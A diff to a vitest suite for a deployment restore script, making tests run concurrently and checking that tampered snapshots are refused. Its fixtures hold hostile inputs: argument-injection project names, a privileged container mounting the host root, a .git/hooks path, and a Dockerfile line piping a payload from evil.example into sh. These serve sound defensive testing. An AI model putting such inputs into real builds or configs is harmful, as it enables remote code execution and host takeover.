@@ -1,11 +1,11 @@
-import { spawn, spawnSync } from "node:child_process";
+import { execFile, spawn, spawnSync } from "node:child_process";
 import crypto from "node:crypto";
 import fs from "node:fs";
 import { tmpdir } from "node:os";
 import path from "node:path";
 import { fileURLToPath } from "node:url";
 
-import { afterEach, describe, expect, it, vi } from "vitest";
+import { afterAll, describe, expect, it, vi } from "vitest";
 
 import {
   PINNED_IMAGES,
@@ -36,7 +36,8 @@ const COMPOSE_AVAILABLE =
 
 const tempDirs: string[] = [];
 
-afterEach(() => {
+// Not after each test: tests here overlap, and one must not remove another's directory.
+afterAll(() => {
   while (tempDirs.length > 0) {
     const dir = tempDirs.pop()!;
     fs.rmSync(dir, { recursive: true, force: true });
@@ -332,30 +333,37 @@ function buildSnapshotFixture(options: FixtureOptions = {}) {
   };
 }
 
-function runRestore(
+/** Runs a Node script without blocking the tests that overlap with this one. */
+function runNode(args: string[], env: Record<string, string | undefined>): Promise<{ status: number | null; stdout: string; stderr: string }> {
+  return new Promise((resolve) => {
+    const child = execFile(
+      process.execPath,
+      args,
+      { cwd: REPO_ROOT, env: env as NodeJS.ProcessEnv, encoding: "utf8", timeout: 30_000 },
+      (_error, stdout, stderr) => resolve({ status: child.exitCode, stdout, stderr }),
+    );
+    child.stdin!.end();
+  });
+}
+
+async function runRestore(
   fixture: ReturnType<typeof buildSnapshotFixture>,
   extraEnv: Record<string, string | undefined> = {},
   args: string[] = ["--snapshot", fixture.snapshotId],
 ) {
-  const result = spawnSync(
-    process.execPath,
+  const result = await runNode(
     [RESTORE_SCRIPT, ...args],
     {
-      cwd: REPO_ROOT,
-      env: {
-        ...process.env,
-        CONFAB_REPO_ROOT: fixture.fakeRepoRoot,
-        CONFAB_BACKUP_DIR: fixture.backupDir,
-        CONFAB_COMPOSE_FILE: fixture.composeTarget,
-        CONFAB_ENV_FILE: fixture.envTarget,
-        // A restore with no compose.yaml in place that names a project must be told one.
-        ...(fs.existsSync(fixture.composeTarget) && /^name:\s/m.test(fs.readFileSync(fixture.composeTarget, "utf8"))
-          ? {}
-          : { CONFAB_PROJECT: "confab" }),
-        ...extraEnv,
-      },
-      encoding: "utf8",
-      timeout: 30_000,
+      ...process.env,
+      CONFAB_REPO_ROOT: fixture.fakeRepoRoot,
+      CONFAB_BACKUP_DIR: fixture.backupDir,
+      CONFAB_COMPOSE_FILE: fixture.composeTarget,
+      CONFAB_ENV_FILE: fixture.envTarget,
+      // A restore with no compose.yaml in place that names a project must be told one.
+      ...(fs.existsSync(fixture.composeTarget) && /^name:\s/m.test(fs.readFileSync(fixture.composeTarget, "utf8"))
+        ? {}
+        : { CONFAB_PROJECT: "confab" }),
+      ...extraEnv,
     },
   );
   return {
@@ -561,8 +569,8 @@ describe("the checksum pass a drill can be asked to leave", () => {
   });
 });
 
-describe("restore.mjs security & rollback process seam", () => {
-  it("rejects tampered manifests (unknown name, external non-env/compose, setuid mode, world-readable env) before any disk write", () => {
+describe.concurrent("restore.mjs security & rollback process seam", () => {
+  it("rejects tampered manifests (unknown name, external non-env/compose, setuid mode, world-readable env) before any disk write", async () => {
     // 1. Unknown config file name
     {
       const fixture = buildSnapshotFixture({
@@ -578,7 +586,7 @@ describe("restore.mjs security & rollback process seam", () => {
         ],
       });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/allowlist/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -593,7 +601,7 @@ describe("restore.mjs security & rollback process seam", () => {
         caddyfileScope: "external",
         caddyfileOriginalPath: outsideTarget,
       });
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/external/i);
       expect(fs.existsSync(outsideTarget)).toBe(false);
@@ -604,7 +612,7 @@ describe("restore.mjs security & rollback process seam", () => {
     for (const mode of ["4755", "2755", "1777"]) {
       const fixture = buildSnapshotFixture({ composeMode: mode });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status, `mode ${mode}`).not.toBe(0);
       expect(res.output, `mode ${mode}`).toMatch(/setuid|setgid|sticky|special/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -614,14 +622,14 @@ describe("restore.mjs security & rollback process seam", () => {
     // 4. World-readable env mode (0644)
     {
       const fixture = buildSnapshotFixture({ envMode: "0644" });
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/0640|ceiling/i);
       expect(fs.existsSync(fixture.envTarget)).toBe(false);
     }
   });
 
-  it("rejects mismatched canonical repo paths (.git/hooks attack) and unauthorized executable modes before any disk write", () => {
+  it("rejects mismatched canonical repo paths (.git/hooks attack) and unauthorized executable modes before any disk write", async () => {
     // 1. buildScript pointing at .git/hooks/post-checkout with mode 0755
     {
       const fixture = buildSnapshotFixture({
@@ -637,7 +645,7 @@ describe("restore.mjs security & rollback process seam", () => {
         ],
       });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/canonical/i);
       expect(fs.existsSync(path.join(fixture.fakeRepoRoot, ".git", "hooks", "post-checkout"))).toBe(false);
@@ -651,7 +659,7 @@ describe("restore.mjs security & rollback process seam", () => {
         caddyfileOriginalPath: "scripts/hijack.mjs",
       });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/canonical/i);
       expect(fs.existsSync(path.join(fixture.fakeRepoRoot, "scripts", "hijack.mjs"))).toBe(false);
@@ -662,7 +670,7 @@ describe("restore.mjs security & rollback process seam", () => {
     {
       const fixture = buildSnapshotFixture({ caddyfileMode: "0755" });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/0644|ceiling/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -712,7 +720,7 @@ describe("restore.mjs security & rollback process seam", () => {
     }
   });
 
-  it("rejects unsafe deployment projectName and CONFAB_PROJECT before invoking container tooling or writing files", () => {
+  it("rejects unsafe deployment projectName and CONFAB_PROJECT before invoking container tooling or writing files", async () => {
     const installSentinelDocker = (root: string, markerFile: string) => {
       const binDir = path.join(root, "sentinel-bin");
       fs.mkdirSync(binDir, { recursive: true });
@@ -730,7 +738,7 @@ describe("restore.mjs security & rollback process seam", () => {
       const fixture = buildSnapshotFixture({ projectName: "--project-directory=/tmp" });
       const dockerCalled = path.join(fixture.root, "docker-called.txt");
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture, { PATH: installSentinelDocker(fixture.root, dockerCalled) });
+      const res = await runRestore(fixture, { PATH: installSentinelDocker(fixture.root, dockerCalled) });
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/projectName|project name/i);
       expect(fs.existsSync(dockerCalled)).toBe(false);
@@ -742,7 +750,7 @@ describe("restore.mjs security & rollback process seam", () => {
       const fixture = buildSnapshotFixture();
       const dockerCalled = path.join(fixture.root, "docker-called.txt");
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture, {
+      const res = await runRestore(fixture, {
         PATH: installSentinelDocker(fixture.root, dockerCalled),
         CONFAB_PROJECT: "-f/tmp/evil.yaml",
       });
@@ -764,7 +772,7 @@ describe("restore.mjs security & rollback process seam", () => {
     ]);
   });
 
-  it("validates compose.yaml in memory before writing any file to disk", () => {
+  it("validates compose.yaml in memory before writing any file to disk", async () => {
     // Tampered raw compose.yaml with privileged: true while compose.rendered.json looks clean
     {
       const tamperedCompose = REAL_COMPOSE_YAML.replace(
@@ -773,7 +781,7 @@ describe("restore.mjs security & rollback process seam", () => {
       );
       const fixture = buildSnapshotFixture({ composeYaml: tamperedCompose });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/privileged/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -788,7 +796,7 @@ describe("restore.mjs security & rollback process seam", () => {
       )}`;
       const fixture = buildSnapshotFixture({ composeYaml: tamperedCompose });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/caddy and workerd/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -803,7 +811,7 @@ describe("restore.mjs security & rollback process seam", () => {
       );
       const fixture = buildSnapshotFixture({ composeYaml: tamperedCompose });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/security_opt|no-new-privileges/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -818,7 +826,7 @@ describe("restore.mjs security & rollback process seam", () => {
       );
       const fixture = buildSnapshotFixture({ composeYaml: tamperedCompose });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/environment/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -833,7 +841,7 @@ describe("restore.mjs security & rollback process seam", () => {
       );
       const fixture = buildSnapshotFixture({ composeYaml: tamperedCompose });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/ports/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -848,7 +856,7 @@ describe("restore.mjs security & rollback process seam", () => {
       );
       const fixture = buildSnapshotFixture({ composeYaml: tamperedCompose });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-      const res = runRestore(fixture);
+      const res = await runRestore(fixture);
       expect(res.status).not.toBe(0);
       expect(res.output).toMatch(/networks/i);
       expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
@@ -856,14 +864,14 @@ describe("restore.mjs security & rollback process seam", () => {
     }
   });
 
-  it("rejects symlink escape inside repository root before writing any file", () => {
+  it("rejects symlink escape inside repository root before writing any file", async () => {
     const fixture = buildSnapshotFixture();
     const escapeDir = mkTempDir("confab-symlink-escape-");
     // Replace repo/docker with a symlink pointing outside repoRoot
     fs.symlinkSync(escapeDir, path.join(fixture.fakeRepoRoot, "docker"));
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
 
-    const res = runRestore(fixture);
+    const res = await runRestore(fixture);
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/symlink|symbolic link|outside/i);
     expect(fs.existsSync(path.join(escapeDir, "Caddyfile"))).toBe(false);
@@ -871,7 +879,7 @@ describe("restore.mjs security & rollback process seam", () => {
     expect(fs.existsSync(fixture.envTarget)).toBe(false);
   });
 
-  it("deletes newly created config files on rollback, restores overwritten files, and enforces 0640 env permissions", () => {
+  it("deletes newly created config files on rollback, restores overwritten files, and enforces 0640 env permissions", async () => {
     const fixture = buildSnapshotFixture();
     // compose.yaml pre-exists (should be restored on rollback);
     // envTarget, docker/Caddyfile, and wrangler.jsonc do NOT exist (must be DELETED on rollback).
@@ -884,7 +892,7 @@ describe("restore.mjs security & rollback process seam", () => {
       recordEnvModeFile: observedEnvModeFile,
     });
 
-    const res = runRestore(fixture, { PATH: fakePath });
+    const res = await runRestore(fixture, { PATH: fakePath });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(CREATE_REACHED);
 
@@ -904,7 +912,7 @@ describe("restore.mjs security & rollback process seam", () => {
     expect(fs.existsSync(path.join(fixture.fakeRepoRoot, "wrangler.jsonc"))).toBe(false);
   });
 
-  it("ignores untrusted manifest originalPath for env and compose and restores only to operator-supplied CLI/env targets", () => {
+  it("ignores untrusted manifest originalPath for env and compose and restores only to operator-supplied CLI/env targets", async () => {
     const untrustedDir = mkTempDir("confab-untrusted-orig-");
     const untrustedEnvOrig = path.join(untrustedDir, "untrusted.env");
     const untrustedComposeOrig = path.join(untrustedDir, "untrusted-compose.yaml");
@@ -940,7 +948,7 @@ describe("restore.mjs security & rollback process seam", () => {
       recordEnvModeFile: observedEnvModeFile,
     });
 
-    const res = runRestore(fixture, { PATH: fakePath });
+    const res = await runRestore(fixture, { PATH: fakePath });
     expect(res.status).not.toBe(0);
     // Operator's envTarget was written (mode 0640) before failing on compose create and rolled back.
     expect(fs.readFileSync(observedEnvModeFile, "utf8")).toBe("0640");
@@ -979,19 +987,19 @@ const WITH_EGRESS = (rendered: Record<string, any>) => {
 // workerd runs as UID/GID 65532 and reads the env file through group 65532.
 // An operator who is not root cannot chown a file to a group they are not in,
 // so the restore asks the pinned root helper container to do it.
-describe.skipIf(process.getuid?.() === 0)("an env file restored by an operator who is not root", () => {
+describe.skipIf(process.getuid?.() === 0)("an env file restored by an operator who is not root", { concurrent: true }, () => {
   function readCalls(file: string): string[][] {
     return fs.existsSync(file)
       ? fs.readFileSync(file, "utf8").trim().split("\n").map((line) => JSON.parse(line) as string[])
       : [];
   }
 
-  it("gets group 65532 from the root helper before Compose is asked to create anything", () => {
+  it("gets group 65532 from the root helper before Compose is asked to create anything", async () => {
     const fixture = buildSnapshotFixture();
     const callsFile = path.join(fixture.root, "calls.jsonl");
     const fakePath = installFakeDocker(fixture, { failOnComposeCreate: true, recordCallsFile: callsFile });
 
-    const res = runRestore(fixture, { PATH: fakePath });
+    const res = await runRestore(fixture, { PATH: fakePath });
     expect(res.output).toMatch(CREATE_REACHED);
 
     const calls = readCalls(callsFile);
@@ -1010,14 +1018,14 @@ describe.skipIf(process.getuid?.() === 0)("an env file restored by an operator w
     expect(path.basename(mountSource)).toMatch(/^\.production\.env\.tmp-/);
   });
 
-  it("stops before anything else is written or stopped when the helper cannot run, and keeps the env file in place", () => {
+  it("stops before anything else is written or stopped when the helper cannot run, and keeps the env file in place", async () => {
     const fixture = buildSnapshotFixture();
     const previousEnv = "APP_URL=https://previous.example.test\n";
     fs.writeFileSync(fixture.envTarget, previousEnv, { mode: 0o640 });
     const callsFile = path.join(fixture.root, "calls.jsonl");
     const fakePath = installFakeDocker(fixture, { recordCallsFile: callsFile, helperChown: "fail" });
 
-    const res = runRestore(fixture, { PATH: fakePath });
+    const res = await runRestore(fixture, { PATH: fakePath });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/group 65532/);
     expect(res.output).toMatch(/injected helper failure/);
@@ -1028,12 +1036,12 @@ describe.skipIf(process.getuid?.() === 0)("an env file restored by an operator w
     expect(fs.existsSync(path.join(fixture.fakeRepoRoot, "wrangler.jsonc"))).toBe(false);
   });
 
-  it("refuses a snapshot env mode workerd could not read through its group, before writing anything", () => {
+  it("refuses a snapshot env mode workerd could not read through its group, before writing anything", async () => {
     const fixture = buildSnapshotFixture({ envMode: "0600" });
     const callsFile = path.join(fixture.root, "calls.jsonl");
     const fakePath = installFakeDocker(fixture, { recordCallsFile: callsFile });
 
-    const res = runRestore(fixture, { PATH: fakePath });
+    const res = await runRestore(fixture, { PATH: fakePath });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/0600/);
     expect(res.output).toMatch(/no live state was changed/);
@@ -1042,11 +1050,11 @@ describe.skipIf(process.getuid?.() === 0)("an env file restored by an operator w
   });
 });
 
-describe("the email override across a restore", () => {
-  it("runs every Compose command the way an operator does: from the project directory, with no -f", () => {
+describe.concurrent("the email override across a restore", () => {
+  it("runs every Compose command the way an operator does: from the project directory, with no -f", async () => {
     const fixture = buildSnapshotFixture({ envContent: `${SMTP_ENV}${EMAIL_ON}`, mutateRenderedCompose: WITH_EGRESS });
     const callsFile = path.join(fixture.root, "compose-calls.jsonl");
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { failOnComposeCreate: true, recordComposeArgsFile: callsFile }),
     });
     expect(res.output).toMatch(CREATE_REACHED);
@@ -1064,36 +1072,36 @@ describe("the email override across a restore", () => {
     expect(res.output).not.toMatch(/no route to the mail server/);
   });
 
-  it("warns with the exact fix when email is configured but the override is not", () => {
+  it("warns with the exact fix when email is configured but the override is not", async () => {
     const fixture = buildSnapshotFixture({ envContent: SMTP_ENV });
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).toMatch(/no route to the mail server/);
     expect(res.output).toContain(`COMPOSE_FILE=compose.yaml:compose.email.yaml`);
     expect(res.output).toContain("docker compose up -d");
     expect(res.output).not.toContain("smtp.example.com");
   });
 
-  it("warns when email is configured in the colon form workerd also reads", () => {
+  it("warns when email is configured in the colon form workerd also reads", async () => {
     const fixture = buildSnapshotFixture({ envContent: SMTP_ENV.replace("SMTP_HOST=", "SMTP_HOST: ") });
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).toMatch(/no route to the mail server/);
   });
 
-  it("says nothing about email when email is off", () => {
+  it("says nothing about email when email is off", async () => {
     const fixture = buildSnapshotFixture();
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).toMatch(CREATE_REACHED);
     expect(res.output).not.toMatch(/mail server/);
   });
 });
 
-describe("a restored env file that tells Compose to load other files", () => {
+describe.concurrent("a restored env file that tells Compose to load other files", () => {
   const POLYGLOT = fs.readFileSync(
     path.join(REPO_ROOT, "test", "unit", "fixtures", "polyglot-production.env"),
     "utf8",
   );
 
-  it("is refused before any file is written or Docker is asked anything", () => {
+  it("is refused before any file is written or Docker is asked anything", async () => {
     for (const envContent of [
       POLYGLOT,
       `${SMTP_ENV}COMPOSE_FILE: compose.yaml:env/production.env\n`,
@@ -1103,7 +1111,7 @@ describe("a restored env file that tells Compose to load other files", () => {
       const fixture = buildSnapshotFixture({ envContent });
       fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
       const callsFile = path.join(fixture.root, "compose-calls.jsonl");
-      const res = runRestore(fixture, {
+      const res = await runRestore(fixture, {
         PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }),
       });
       expect(res.status).not.toBe(0);
@@ -1118,8 +1126,8 @@ describe("a restored env file that tells Compose to load other files", () => {
   });
 });
 
-describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself loads", () => {
-  function restoreWithRealCompose(
+describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself loads", { concurrent: true }, () => {
+  async function restoreWithRealCompose(
     options: FixtureOptions,
     prepare: (fixture: ReturnType<typeof buildSnapshotFixture>) => void = () => {},
   ) {
@@ -1127,14 +1135,14 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
     prepare(fixture);
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
     });
     return { fixture, res };
   }
 
   function expectRefusedAndRolledBack(
-    { fixture, res }: ReturnType<typeof restoreWithRealCompose>,
+    { fixture, res }: Awaited<ReturnType<typeof restoreWithRealCompose>>,
     pattern: RegExp,
   ) {
     expect(res.status).not.toBe(0);
@@ -1145,18 +1153,18 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     expect(fs.existsSync(fixture.envTarget)).toBe(false);
   }
 
-  it("accepts compose.yaml alone and compose.yaml plus compose.email.yaml as Compose renders them", () => {
+  it("accepts compose.yaml alone and compose.yaml plus compose.email.yaml as Compose renders them", async () => {
     for (const [envContent, mutate] of [
       [undefined, undefined],
       [`${SMTP_ENV}${EMAIL_ON}`, WITH_EGRESS],
     ] as const) {
-      const { res } = restoreWithRealCompose({ envContent, mutateRenderedCompose: mutate });
+      const { res } = await restoreWithRealCompose({ envContent, mutateRenderedCompose: mutate });
       expect(res.output, envContent).toMatch(/Restored deployment configuration validated/);
       expect(res.output, envContent).toMatch(CREATE_REACHED);
     }
   });
 
-  it("accepts an install directory the operator reached through a symbolic link", () => {
+  it("accepts an install directory the operator reached through a symbolic link", async () => {
     const fixture = buildSnapshotFixture();
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
@@ -1164,7 +1172,7 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     // resolves ./docker/Caddyfile against PWD when it names the same directory.
     const link = path.join(fixture.root, "install-link");
     fs.symlinkSync(fixture.fakeRepoRoot, link);
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
       PWD: link,
     });
@@ -1172,13 +1180,13 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     expect(res.output).toMatch(CREATE_REACHED);
   });
 
-  it("accepts CONFAB_COMPOSE_FILE given through a symbolic link while the scripts run from the real directory", () => {
+  it("accepts CONFAB_COMPOSE_FILE given through a symbolic link while the scripts run from the real directory", async () => {
     const fixture = buildSnapshotFixture();
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
     const link = path.join(fixture.root, "install-link");
     fs.symlinkSync(fixture.fakeRepoRoot, link);
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
       CONFAB_COMPOSE_FILE: path.join(link, "compose.yaml"),
       PWD: fixture.fakeRepoRoot,
@@ -1187,13 +1195,13 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     expect(res.output).toMatch(CREATE_REACHED);
   });
 
-  it("after a failed restore, points the read-only command at the snapshot's copies, not the files the rollback put back", () => {
+  it("after a failed restore, points the read-only command at the snapshot's copies, not the files the rollback put back", async () => {
     const fixture = buildSnapshotFixture();
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
     const previousCompose = REAL_COMPOSE_YAML.replace(`image: ${PINNED_IMAGES.caddy}`, "image: caddy:previous");
     expect(previousCompose).not.toBe(REAL_COMPOSE_YAML);
     fs.writeFileSync(fixture.composeTarget, previousCompose);
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
     });
     expect(res.output).toMatch(CREATE_REACHED);
@@ -1209,9 +1217,9 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     expect(JSON.parse(rendered.stdout).services.caddy.image).toBe(PINNED_IMAGES.caddy);
   });
 
-  it("refuses a service that only Compose's own file selection adds (compose.override.yaml)", () => {
+  it("refuses a service that only Compose's own file selection adds (compose.override.yaml)", async () => {
     expectRefusedAndRolledBack(
-      restoreWithRealCompose({}, (fixture) =>
+      await restoreWithRealCompose({}, (fixture) =>
         fs.writeFileSync(
           path.join(fixture.fakeRepoRoot, "compose.override.yaml"),
           'services:\n  pwn:\n    image: busybox\n    privileged: true\n    volumes: ["/:/host"]\n',
@@ -1221,9 +1229,9 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     );
   });
 
-  it("refuses the egress network when the env file does not turn on compose.email.yaml", () => {
+  it("refuses the egress network when the env file does not turn on compose.email.yaml", async () => {
     expectRefusedAndRolledBack(
-      restoreWithRealCompose({ envContent: SMTP_ENV }, (fixture) =>
+      await restoreWithRealCompose({ envContent: SMTP_ENV }, (fixture) =>
         fs.copyFileSync(
           path.join(fixture.fakeRepoRoot, "compose.email.yaml"),
           path.join(fixture.fakeRepoRoot, "compose.override.yaml"),
@@ -1233,9 +1241,9 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     );
   });
 
-  it("refuses a compose.email.yaml that does more than add the egress network", () => {
+  it("refuses a compose.email.yaml that does more than add the egress network", async () => {
     expectRefusedAndRolledBack(
-      restoreWithRealCompose({ envContent: `${SMTP_ENV}${EMAIL_ON}`, mutateRenderedCompose: WITH_EGRESS }, (fixture) =>
+      await restoreWithRealCompose({ envContent: `${SMTP_ENV}${EMAIL_ON}`, mutateRenderedCompose: WITH_EGRESS }, (fixture) =>
         fs.writeFileSync(
           path.join(fixture.fakeRepoRoot, "compose.email.yaml"),
           REAL_EMAIL_OVERRIDE.replace("    networks:\n      - egress\n", "    privileged: true\n    networks:\n      - egress\n"),
@@ -1246,28 +1254,28 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
   });
 });
 
-describe("a snapshot from before Caddy lost the env file", () => {
-  it("restores it but warns that Caddy gets the whole env file again", () => {
+describe.concurrent("a snapshot from before Caddy lost the env file", () => {
+  it("restores it but warns that Caddy gets the whole env file again", async () => {
     const oldCompose = REAL_COMPOSE_YAML.replace(
       /    environment:\n      CONFAB_DOMAIN: [^\n]*\n      CONFAB_ACME_EMAIL: [^\n]*\n/,
       "    env_file:\n      - path: ${CONFAB_ENV_FILE:-./env/production.env}\n        required: true\n",
     );
     expect(oldCompose).not.toBe(REAL_COMPOSE_YAML);
     const fixture = buildSnapshotFixture({ composeYaml: oldCompose });
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).toMatch(CREATE_REACHED);
     expect(res.output).toMatch(/gives Caddy the whole env file/);
   });
 
-  it("does not warn for the current compose.yaml", () => {
+  it("does not warn for the current compose.yaml", async () => {
     const fixture = buildSnapshotFixture();
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).not.toMatch(/gives Caddy the whole env file/);
   });
 });
 
-describe("build inputs a snapshot carries", () => {
-  it("are never written; the restore names the ones that differ, without their content, and the commit to check out", () => {
+describe.concurrent("build inputs a snapshot carries", () => {
+  it("are never written; the restore names the ones that differ, without their content, and the commit to check out", async () => {
     const hostileDockerfile = "FROM alpine:3.20\nRUN wget -O- https://evil.example/payload | sh\n";
     const checkoutDockerfileText = "FROM node:26.12.1-trixie-slim AS build\n";
     const packageText = '{ "name": "confab" }\n';
@@ -1298,7 +1306,7 @@ describe("build inputs a snapshot carries", () => {
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, "wrangler.jsonc"), REAL_WRANGLER_JSONC);
     const dockerfileAtRender = path.join(fixture.root, "dockerfile-at-render");
 
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, {
         failOnComposeCreate: true,
         copyAtComposeConfig: [[checkoutDockerfile, dockerfileAtRender]],
@@ -1531,6 +1539,12 @@ describe("Compose output that can quote the env file", () => {
   });
 });
 
+/**
+ * A shell script whose process ends by `signal`. The shell becomes another
+ * program first, because bash, which is /bin/sh on some systems, ignores SIGQUIT.
+ */
+const endedBy = (signal: string) => `(while kill -${signal.slice(3)} $$ 2>/dev/null; do sleep 0.01; done) > /dev/null 3>&- & exec sleep 30`;
+
 describe("a command run in a session of its own", () => {
   /** Runs `body` in a process whose commands get their own session, and returns what it printed as JSON. */
   function inOwnSession(body: string) {
@@ -1571,7 +1585,7 @@ const input = "x".repeat(4 * 1024 * 1024);
 `;
 
   it.each(["SIGINT", "SIGTERM", "SIGHUP", "SIGQUIT"])("starts again, with all its input, when a %s ends it before it runs while its input is being written", (signal) => {
-    const result = inOwnSession(`${firstChild(`kill -${signal.slice(3)} $$`)}
+    const result = inOwnSession(`${firstChild(endedBy(signal))}
 const { status, stdout } = ops.run("wc", ["-c"], { input });
 return { status, bytes: Number(stdout), starts };`);
     expect(result.starts).toEqual([[signal, "EPIPE", ""], [null, null, "s"]]);
@@ -1590,7 +1604,7 @@ return { message: failure("wc", ["-c"], { input, timeoutMs: 1000 }), starts };`)
   });
 });
 
-describe("a restore over a running stack whose env file the scripts refuse", () => {
+describe.concurrent("a restore over a running stack whose env file the scripts refuse", () => {
   const REFUSED_LINE = "COMPOSE_PROFILES=debug\n";
   const LIVE_ENV = "APP_URL=https://chat.example.test\nCONFAB_DOMAIN=chat.example.test\nCONFAB_ACME_EMAIL=ops@example.test\n";
 
@@ -1720,11 +1734,11 @@ process.exit(1);
     return fixture;
   }
 
